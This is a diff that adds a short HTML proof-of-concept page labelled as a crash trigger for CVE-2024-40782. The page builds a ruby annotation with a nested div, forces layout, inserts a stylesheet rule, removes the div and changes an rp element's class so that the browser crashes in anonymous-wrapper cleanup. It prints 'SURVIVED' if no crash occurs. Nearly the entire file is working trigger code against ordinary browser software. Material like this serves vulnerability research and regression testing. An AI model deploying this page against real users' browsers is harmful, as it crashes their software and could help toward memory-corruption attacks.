@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html><head><title>v92b CVE-2024-40782 PoC2</title>
+<style>body{background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap}
+.rpclass:last-child { display: contents; }
+</style>
+</head><body>
+<div id="out"></div>
+<script>
+document.getElementById('out').textContent = 'BUILD:v92b CVE-2024-40782 PoC2 (style mutation)\nLoading crash trigger...\n';
+</script>
+<!-- CVE-2024-40782 PoC2: ruby + div removal + rp class change triggers destroyAndCleanUpAnonymousWrappers crash -->
+<ruby id="ruby92" style="position: absolute; left: -9999px;">
+  <rb>line-wrapped<div id="div92"></div> base</rb>
+  <rp>(</rp>
+  <rt>annotation</rt>
+  <rp class="rpclass" id="rp92">)</rp>
+</ruby>
+<script>
+document.body.clientWidth;
+document.styleSheets[0].insertRule("dummy92 {}");
+document.getElementById('div92').remove();
+document.body.clientWidth;
+document.getElementById('rp92').classList.remove("rpclass");
+document.getElementById('out').textContent += 'If you see this, PoC2 did NOT crash.\n=== SURVIVED ===\n';
+</script>
+</body></html>
